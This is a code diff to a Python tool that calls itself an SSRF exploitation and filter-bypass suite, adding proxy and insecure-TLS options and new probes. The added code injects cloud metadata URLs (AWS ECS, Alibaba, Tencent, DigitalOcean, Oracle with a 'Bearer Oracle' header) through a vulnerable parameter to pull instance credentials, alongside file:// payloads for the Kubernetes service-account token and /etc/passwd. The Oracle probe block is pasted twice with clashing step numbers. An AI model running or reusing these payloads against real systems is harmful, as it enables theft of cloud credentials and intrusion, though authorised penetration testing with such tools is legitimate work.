@@ -15,6 +15,7 @@ import json
 import os
 import re
 import socket
+import ssl
 import struct
 import sys
 import time
@@ -27,9 +28,13 @@ _COMMON_DIR = os.path.abspath(os.path.join(os.path.dirname(__file__), "..", ".."
 if _COMMON_DIR not in sys.path:
     sys.path.insert(0, _COMMON_DIR)
 from artex_guard import (
+    allow_internal_targets as _guard_allow_internal,
     check_ssrf_url as _guard_url,
     guarded_urlopen as _guarded_urlopen,
     enforce_program_profile as _enforce_program_profile,
+    insecure_tls_enabled as _insecure_tls_enabled,
+    scale_timeout as _scale_timeout,
+    truncate_text as _truncate_text,
 )
 
 # Regex patterns for harvested credentials and sensitive proof
@@ -100,13 +105,27 @@ class IPEncoder:
 
 class CloudSSRFSuite:
     def __init__(self, target_endpoint: str, param_name: str = "url", method: str = "GET",
-                 oob_domain: Optional[str] = None, timeout: int = 5):
+                 oob_domain: Optional[str] = None, timeout: int = 5,
+                 proxy: str = "", allow_private_lab: Optional[bool] = None,
+                 strict_dns: Optional[bool] = None, insecure: Optional[bool] = None):
         self.target_endpoint = target_endpoint
         self.param_name = param_name
         self.method = method.upper()
         self.oob_domain = oob_domain
-        self.timeout = timeout
+        self.timeout = _scale_timeout(timeout)
+        self.proxy = (proxy or os.environ.get("HTTPS_PROXY") or os.environ.get("HTTP_PROXY") or "").strip()
+        self.allow_private_lab = _guard_allow_internal() if allow_private_lab is None else bool(allow_private_lab)
+        self.strict_dns = (os.environ.get("ARTEX_STRICT_DNS") == "1") if strict_dns is None else bool(strict_dns)
+        self.insecure = _insecure_tls_enabled() if insecure is None else bool(insecure)
         self.results = []
+
+    def _ssl_context(self):
+        if not self.insecure:
+            return None
+        ctx = ssl.create_default_context()
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+        return ctx
 
     def build_test_url(self, payload: str) -> str:
         """Inject payload into target endpoint."""
@@ -133,14 +152,34 @@ class CloudSSRFSuite:
             headers.update(extra_headers)
 
         eff_method = (http_method or self.method or "GET").upper()
-        _enforce_program_profile(self.target_endpoint, method=eff_method)
-        _guard_url(self.target_endpoint)
+        if self.strict_dns:
+            os.environ["ARTEX_STRICT_DNS"] = "1"
+        _enforce_program_profile(
+            self.target_endpoint,
+            method=eff_method,
+            allow_internal=self.allow_private_lab,
+            skip_dns=bool(self.proxy),
+        )
+        _guard_url(
+            self.target_endpoint,
+            allow_internal=self.allow_private_lab,
+            skip_dns=bool(self.proxy),
+        )
+        ssl_ctx = self._ssl_context()
 
         if eff_method == "GET":
             req_url = self.build_test_url(payload_url)
             req = urllib.request.Request(req_url, headers=headers, method="GET")
             try:
-                with _guarded_urlopen(req, timeout=self.timeout, method="GET") as resp:
+                with _guarded_urlopen(
+                    req,
+                    timeout=self.timeout,
+                    context=ssl_ctx,
+                    method="GET",
+                    allow_internal=self.allow_private_lab,
+                    skip_dns=bool(self.proxy),
+                    proxy=self.proxy,
+                ) as resp:
                     status = resp.status
                     body = resp.read().decode("utf-8", errors="replace")
                     resp_headers = dict(resp.headers)
@@ -151,12 +190,20 @@ class CloudSSRFSuite:
             except Exception as e:
                 return 0, str(e), {}
         else:
-            # PUT / POST request (supports IMDSv2 token PUT handshake when Vector B permits method override)
+            # PUT / POST / PATCH request (supports IMDSv2 token PUT handshake when Vector B permits method override)
             data = urllib.parse.urlencode({self.param_name: payload_url}).encode("utf-8")
             headers["Content-Type"] = "application/x-www-form-urlencoded"
             req = urllib.request.Request(self.target_endpoint, data=data, headers=headers, method=eff_method)
             try:
-                with _guarded_urlopen(req, timeout=self.timeout, method=eff_method) as resp:
+                with _guarded_urlopen(
+                    req,
+                    timeout=self.timeout,
+                    context=ssl_ctx,
+                    method=eff_method,
+                    allow_internal=self.allow_private_lab,
+                    skip_dns=bool(self.proxy),
+                    proxy=self.proxy,
+                ) as resp:
                     status = resp.status
                     body = resp.read().decode("utf-8", errors="replace")
                     return status, body, dict(resp.headers)
@@ -266,7 +313,28 @@ class CloudSSRFSuite:
                     "raw_excerpt": body[:500]
                 })
 
-        # 4. Local File Inclusion (LFI / K8s SA Token / Alternate Schemes)
+        # 4. AWS ECS Task Metadata, Alibaba Cloud, Tencent Cloud & DigitalOcean IMDS probes
+        for extra_provider, extra_url in (
+            ("AWS_ECS_METADATA", "http://169.254.170.2/v2/credentials/"),
+            ("ALIBABA_CLOUD_IMDS", "http://100.100.100.200/latest/meta-data/ram/security-credentials/"),
+            ("TENCENT_CLOUD_IMDS", "http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/"),
+            ("DIGITALOCEAN_IMDS", "http://169.254.169.254/metadata/v1.json"),
+        ):
+            status, body, _ = self.dispatch_probe(extra_url)
+            if status == 200 and body.strip() and not body.lstrip().startswith("<"):
+                proof = self.extract_proof(body)
+                if proof or any(k in body.lower() for k in ("accesskeyid", "droplet_id", "security-credentials", "token")):
+                    findings.append({
+                        "vector": "VECTOR_A_URL_ONLY",
+                        "cloud_provider": extra_provider,
+                        "bypass_type": "standard",
+                        "probe_url": extra_url,
+                        "status_code": status,
+                        "proof": proof or {"raw_metadata": _truncate_text(body.strip(), 300)},
+                        "raw_excerpt": _truncate_text(body, 500),
+                    })
+
+        # 5. Local File Inclusion (LFI / K8s SA Token / Alternate Schemes)
         lfi_payloads = [
             "file:///var/run/secrets/kubernetes.io/serviceaccount/token",
             "file:///etc/passwd",
@@ -287,6 +355,20 @@ class CloudSSRFSuite:
                     "proof": proof,
                     "raw_excerpt": body[:500]
                 })
+
+        # 4. Oracle Cloud Infrastructure (OCI) IMDSv2 with Authorization: Bearer Oracle
+        oci_url = "http://169.254.169.254/opc/v2/instance/"
+        status, body, _ = self.dispatch_probe(oci_url, extra_headers={"Authorization": "Bearer Oracle"})
+        if status == 200 and body and ("ocid1." in body or "compartmentId" in body):
+            findings.append({
+                "vector": "VECTOR_B_HEADER_INJECTED",
+                "cloud_provider": "ORACLE_CLOUD_IMDSv2",
+                "bypass_type": "bearer_oracle_header",
+                "probe_url": oci_url,
+                "status_code": status,
+                "proof": self.extract_proof(body) or {"instance_metadata": _truncate_text(body, 300)},
+                "raw_excerpt": _truncate_text(body, 500),
+            })
 
         return findings
 
@@ -360,6 +442,20 @@ class CloudSSRFSuite:
                 "raw_excerpt": body[:500]
             })
 
+        # 4. Oracle Cloud Infrastructure (OCI) IMDSv2 with Authorization: Bearer Oracle
+        oci_url = "http://169.254.169.254/opc/v2/instance/"
+        status, body, _ = self.dispatch_probe(oci_url, extra_headers={"Authorization": "Bearer Oracle"})
+        if status == 200 and body and ("ocid1." in body or "compartmentId" in body):
+            findings.append({
+                "vector": "VECTOR_B_HEADER_INJECTED",
+                "cloud_provider": "ORACLE_CLOUD_IMDSv2",
+                "bypass_type": "bearer_oracle_header",
+                "probe_url": oci_url,
+                "status_code": status,
+                "proof": self.extract_proof(body) or {"instance_metadata": _truncate_text(body, 300)},
+                "raw_excerpt": _truncate_text(body, 500),
+            })
+
         return findings
 
     def run_vector_c_blind_oob(self) -> Dict:
@@ -404,19 +500,36 @@ def main():
     parser = argparse.ArgumentParser(description="Autonomous Multi-Cloud SSRF Exploitation & Filter Bypass Suite")
     parser.add_argument("--url", required=True, help="Target URL with vulnerable sink or parameter")
     parser.add_argument("--param", default="url", help="Parameter name to inject (default: 'url')")
-    parser.add_argument("--method", default="GET", choices=["GET", "POST"], help="HTTP method (default: GET)")
+    parser.add_argument("--method", default="GET", choices=["GET", "POST", "PUT", "PATCH", "DELETE"], help="HTTP method (default: GET)")
     parser.add_argument("--oob-domain", help="Custom OOB canary domain for blind SSRF")
+    parser.add_argument("--proxy", default="", help="Optional upstream HTTP proxy URL")
+    parser.add_argument("--allow-private-lab", action="store_true", help="Permit RFC1918/loopback targets when authorized")
+    parser.add_argument("--strict-dns", action="store_true", help="Fail closed when DNS resolution fails")
+    parser.add_argument("--insecure", action="store_true", help="Allow self-signed/invalid TLS certificates")
     parser.add_argument("--output", default="cloud_ssrf_report.json", help="Path to write JSON findings")
 
     args = parser.parse_args()
+    if args.allow_private_lab:
+        os.environ["ARTEX_ALLOW_INTERNAL_TARGETS"] = "1"
+    if args.strict_dns:
+        os.environ["ARTEX_STRICT_DNS"] = "1"
+    if args.insecure:
+        os.environ["ARTEX_INSECURE_TLS"] = "1"
     suite = CloudSSRFSuite(
         target_endpoint=args.url,
         param_name=args.param,
         method=args.method,
-        oob_domain=args.oob_domain
+        oob_domain=args.oob_domain,
+        proxy=args.proxy,
+        allow_private_lab=True if args.allow_private_lab else None,
+        strict_dns=True if args.strict_dns else None,
+        insecure=True if args.insecure else None,
     )
 
     results = suite.execute_all()
+    out_dir = os.path.dirname(os.path.abspath(args.output))
+    if out_dir:
+        os.makedirs(out_dir, exist_ok=True)
     with open(args.output, "w", encoding="utf-8") as f:
         json.dump(results, f, indent=2)
 
